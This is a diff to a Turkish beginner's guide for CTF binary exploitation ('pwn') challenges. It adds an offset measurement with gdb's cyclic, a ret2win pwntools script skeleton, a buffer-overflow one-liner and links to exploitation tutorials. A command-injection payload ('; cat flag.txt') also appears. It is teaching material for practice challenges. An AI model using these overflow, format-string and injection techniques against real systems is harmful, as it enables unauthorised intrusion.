@@ -4,6 +4,12 @@ Sana bir program ve genellikle bir `nc adres port` verilir. Program sunucuda ça
 
 > Programı sanal makinede çalıştır. Örnek dosya adı `challenge`.
 
+**Yarışmadan önce kur:**
+
+```bash
+sudo apt install checksec gdb python3-pwntools
+```
+
 Pwn en zor kategorilerden biridir. Bu rehber **kolay soruları** ve doğru başlangıcı anlatır. 20 dakikada ilerleyemezsen başka soruya geç.
 
 ## Sırayla yap
@@ -13,6 +19,8 @@ Pwn en zor kategorilerden biridir. Bu rehber **kolay soruları** ve doğru başl
 3. [Ghidra'da tehlikeli noktayı bul](#3-ghidrada-tehlikeli-noktayı-bul)
 4. [Belirtiyi dene](#4-belirtiyi-dene)
 5. [Sunucuya gönder](#5-sunucuya-gönder)
+6. [Hangi tür, nereden öğrenirim?](#6-daha-ileri-sorular)
+7. [ret2win: çağrılmayan fonksiyona gitmek](#7-ret2win-çağrılmayan-fonksiyona-gitmek)
 
 ## 1. Bağlan ve oyna
 
@@ -36,8 +44,31 @@ Menü varsa her seçeneği dene. Ne sorduğunu not et: isim mi, sayı mı, parol
 
 ## 2. Programa bak
 
+### Kısa yol: pwn karnesi
+
+[ReverseLens](MyCtfTools/ReverseLens/README.md) programı çalıştırmadan okur, sunucuya bağlanmaz:
+
 ```bash
-sudo apt install checksec
+reverselens quick challenge yarismaformati
+```
+
+Ekrandaki `PWN KARNESİ` bölümüne bak. `.c` dosyası verildiyse onu da aynı komutla araca ver.
+
+| Karnede yazan | Ne işine yarar? |
+|---|---|
+| `Korumalar` | Hangi yolun kapalı olduğunu söyler |
+| `TAŞMA` | Hangi fonksiyon kutudan fazlasını okuyor |
+| `Kutunun başından dönüş adresine: 40 bayt` | Kaç harften sonra dönüş adresine gelirsin |
+| `Kutudan 44 bayt sonra bir değişken var, 0x... ile karşılaştırılıyor` | Hangi değişkeni neye çevirmelisin ([4.1](#41-taşma-buffer-overflow)) |
+| `FORMAT STRING` | [4.2](#42-format-string) |
+| `ÇAĞRILMAYAN FONKSİYON` | Gitmen gereken yer ve adresi ([7](#7-ret2win-çağrılmayan-fonksiyona-gitmek)) |
+| `SORU TÜRÜ` ve `REHBER` | Bu rehberde okuyacağın bölüm |
+
+Karne çözümü yazmaz, sana neyi kullanacağını söyler. Araç yoksa aynı bilgileri elle topla:
+
+### Elle
+
+```bash
 file challenge
 strings challenge | grep -iE 'yarismaformati{|flag{'
 strings challenge | grep -iE 'flag|pass|/bin/sh|system'
@@ -71,7 +102,7 @@ Programı Ghidra ile aç ([nasıl?](Reverse.md#6-ghidra-windows-ve-linux)) ve `m
 | `char isim[32]` ama `read(0, isim, 200)` | Kutudan fazla okuyor | Taşma → [4.1](#41-taşma-buffer-overflow) |
 | `printf(isim)` (tırnaksız) | Yazdığın şey komut sayılır | Format string → [4.2](#42-format-string) |
 | `if (yetki != 0)` ve `yetki` hiç değişmiyor | Üzerine yazman isteniyor | Taşma → [4.1](#41-taşma-buffer-overflow) |
-| Hiç çağrılmayan `win`, `flag`, `shell` fonksiyonu | Oraya atlaman isteniyor | "ret2win" sorusu → [6](#6-daha-ileri-sorular) |
+| Hiç çağrılmayan `win`, `flag`, `shell` fonksiyonu | Oraya atlaman isteniyor | "ret2win" sorusu → [7](#7-ret2win-çağrılmayan-fonksiyona-gitmek) |
 | `strcmp(girdi, "...")` | Parola düz yazı | Parolayı gir |
 | `rand()` ve `srand(time(0))` | Sayı tahmin edilebilir | Google: `srand time ctf` |
 | `system(...)` içinde senin yazdığın | Komut ekle | `; cat flag.txt` |
@@ -101,6 +132,12 @@ for i in $(seq 1 200); do
 done
 ```
 
+**Değişkenin belli bir sayı olması gerekiyorsa** (`if (key == 0x41424344)`): Bilgisayar sayıları bellekte **sondan başa** tutar. `0x41424344` için `\x44\x43\x42\x41` yazılır. Önce değişkene kadar olan boşluğu doldur, sonra sayıyı koy. `32` yerine kendi uzaklığını yaz:
+
+```bash
+python3 -c "import sys; sys.stdout.buffer.write(b'A'*32 + b'\x44\x43\x42\x41')" | ./challenge
+```
+
 ### 4.2. Format String
 
 İsim sorulan yere şunu yaz:
@@ -116,6 +153,30 @@ for i in $(seq 1 40); do echo "%$i\$s" | ./challenge 2>/dev/null | grep -aiE 'ya
 ```
 
 Bir sonuç gelmezse aynı şeyi `%$i\$p` ile yap, çıkan hex sayıları CyberChef'te `From Hex` ile çöz. Harfler ters sırada çıkar (`{galf`), 8'li parçaları kendi içinde ters çevir.
+
+### 4.3. Dönüş adresine kaç bayt var?
+
+Karne bunu yazar. Emin olmak için veya karne bulamadıysa `gdb` ile ölç. `cyclic`, her 4 harfi farklı olan bir yazı üretir; çökme anında gördüğün harflerden uzaklık hesaplanır.
+
+```bash
+pwn cyclic 200 > girdi.txt
+gdb ./challenge
+```
+
+`gdb` içinde sırayla:
+
+```text
+run < girdi.txt
+x/wx $rsp
+```
+
+Program 32 bitse ikinci satır yerine `p/x $eip` yaz. Çıkan sayıyı (`0x6161616b` gibi) `gdb`'den çıkıp (`quit`) sor:
+
+```bash
+pwn cyclic -l 0x6161616b
+```
+
+Çıkan sayı uzaklıktır.
 
 ## 5. Sunucuya gönder
 
@@ -135,14 +196,19 @@ Sunucu hemen kapanıyorsa bağlantıyı açık tut:
 
 ## 6. Daha ileri sorular
 
-Aşağıdaki türler hazır bir komutla çözülmez, `pwntools` ile kısa bir betik gerekir. Türün adını bilmek araştırmayı kolaylaştırır:
+Aşağıdaki türler için `pwntools` ile kısa bir betik gerekir. Son sütunda, çözümü adım adım okuyabileceğin örnek var:
 
-| Belirti | Tür | Google'a yaz |
-|---|---|---|
-| Çağrılmayan `win` fonksiyonu var, `No PIE` | ret2win | `ret2win pwntools example` |
-| `win` yok, `NX disabled` | shellcode | `ret2shellcode ctf` |
-| `win` yok, `NX enabled` | ret2libc, ROP | `ret2libc 64 bit ctf` |
-| `malloc`, `free` ve menü var | heap | `heap ctf use after free` |
+| Belirti | Tür | Google'a yaz | Örnek |
+|---|---|---|---|
+| Çağrılmayan `win` fonksiyonu var | ret2win | `ret2win pwntools example` | [Bölüm 7](#7-ret2win-çağrılmayan-fonksiyona-gitmek) |
+| `win` yok, `NX disabled` | shellcode | `ret2shellcode ctf` | [05](https://github.com/cihangungor/CTF/tree/main/pwn/binary_exploitation_101/05-injecting_custom_shellcode) |
+| `win` yok, `NX enabled` | ret2libc, ROP | `ret2libc 64 bit ctf` | [06](https://github.com/cihangungor/CTF/tree/main/pwn/binary_exploitation_101/06-return_to_libc), [ROP Emporium](https://ropemporium.com/) |
+| `PIE enabled` ve format string | önce adres sızdırma | `leak pie format string ctf` | [08](https://github.com/cihangungor/CTF/tree/main/pwn/binary_exploitation_101/08-leak_pie_ret2libc) |
+| Format string, `Partial RELRO` | GOT değiştirme | `got overwrite format string` | [09](https://github.com/cihangungor/CTF/tree/main/pwn/binary_exploitation_101/09-overwriting_got) |
+| `Canary found` ve format string | canary okuma | `bypass canary format string` | [10](https://github.com/cihangungor/CTF/tree/main/pwn/binary_exploitation_101/10-bypassing_canaries) |
+| `malloc`, `free` ve menü var | heap | `heap ctf use after free` | [how2heap](https://github.com/shellphish/how2heap) |
+
+Bu örnekleri **yarışmadan önce** bilgisayarına indir: `git clone https://github.com/cihangungor/CTF`
 
 **Çalışmak için (yarışmadan önce):**
 
@@ -152,8 +218,66 @@ Aşağıdaki türler hazır bir komutla çözülmez, `pwntools` ile kısa bir be
 
 Kendi çözdüğün soruların betiklerini bir klasörde sakla. Yarışmada benzeri çıkarsa yalnızca sayıları değiştirirsin.
 
+## 7. ret2win: çağrılmayan fonksiyona gitmek
+
+Programda flag'i yazdıran bir fonksiyon var ama kimse onu çağırmıyor. En kolay betikli pwn sorusudur, mantığını bir kez anlarsan diğerleri de açılır.
+
+**Ne oluyor?** Bir fonksiyon bitince program "nereye dönecektim?" diye yığındaki **dönüş adresine** bakar. Taşma varsa o adresin üzerine sen yazarsın.
+
+```text
+[ kutu ............... ][ kayıtlı rbp ][ dönüş adresi ]
+  AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA  gitmek istediğin yer
+```
+
+**Üç bilgi lazım:**
+
+| Bilgi | Karnedeki satır | Elle |
+|---|---|---|
+| Dönüş adresine uzaklık | `Kutunun başından dönüş adresine` | [4.3](#43-dönüş-adresine-kaç-bayt-var) |
+| Fonksiyonun adresi | `ÇAĞRILMAYAN FONKSİYON` | `nm challenge \| grep -i win` |
+| 32 bit mi, 64 bit mi? | İlk satır | `file challenge` |
+
+**Betiğin iskeleti.** `BURAYA_...` yazan yerleri sen dolduracaksın. `coz.py` adıyla kaydet:
+
+```python
+from pwn import *
+
+context.binary = "./challenge"        # 32 bit mi 64 bit mi, buradan anlar
+
+s = process("./challenge")            # önce kendi bilgisayarında
+# s = remote("BURAYA_ADRES", BURAYA_PORT)   # çalışınca üstteki satırı sil, bunu aç
+
+print(s.recv())                       # programın sorusunu oku
+
+doldur = b"A" * BURAYA_UZAKLIK        # dönüş adresine kadar boşluk
+hedef = pack(BURAYA_FONKSIYON_ADRESI) # sayıyı belleğin istediği sıraya çevirir
+
+s.sendline(doldur + hedef)
+s.interactive()                       # cevabı ekranda göster
+```
+
+```bash
+python3 coz.py
+```
+
+**Neden `pack`?** Adres `0x401196` ise belleğe `96 11 40 00...` sırasıyla yazılmalı. Elle ters çevirmek yerine `pack` yapar.
+
+**Olmadıysa:**
+
+| Ne oldu? | Neden? |
+|---|---|
+| Program normal bitti | Uzaklık kısa kaldı. [4.3](#43-dönüş-adresine-kaç-bayt-var) ile ölç |
+| `Segmentation fault`, fonksiyonun yazısı hiç çıkmadı | Uzaklık veya adres yanlış |
+| 64 bitte fonksiyonun yazısı çıktı, `system` satırında çöktü | Yığın hizası. Google: `ret2win stack alignment movaps` |
+| `stack smashing detected` | Canary var, bu yol kapalı. [6](#6-daha-ileri-sorular) |
+| Yerelde oldu, sunucuda olmadı | Yanlış satır açık kaldı veya program önce başka bir soru soruyor. `nc` ile bağlanıp sırasına bak |
+| `PIE enabled` | Fonksiyonun adresi her seferinde değişir, önce adres sızdırmak gerekir. [6](#6-daha-ileri-sorular) |
+
+**Fonksiyon bilgi istiyorsa** (karnede `1. bilgi (parametre) 0x... olmalı` yazar): 32 bitte bilgiler yığından, 64 bitte `rdi` ve `rsi` adlı kutulardan okunur. Bu yüzden 64 bitte küçük kod parçaları (gadget) gerekir. Örnek: [04](https://github.com/cihangungor/CTF/tree/main/pwn/binary_exploitation_101/04-ret2win_with_params)
+
 ## Takıldım
 
+- [ ] Karnedeki `REHBER` satırının gösterdiği bölümü okudum.
 - [ ] `-1` ve çok büyük sayı denedim.
 - [ ] Çok uzun metin denedim.
 - [ ] `%p.%p.%p` denedim.
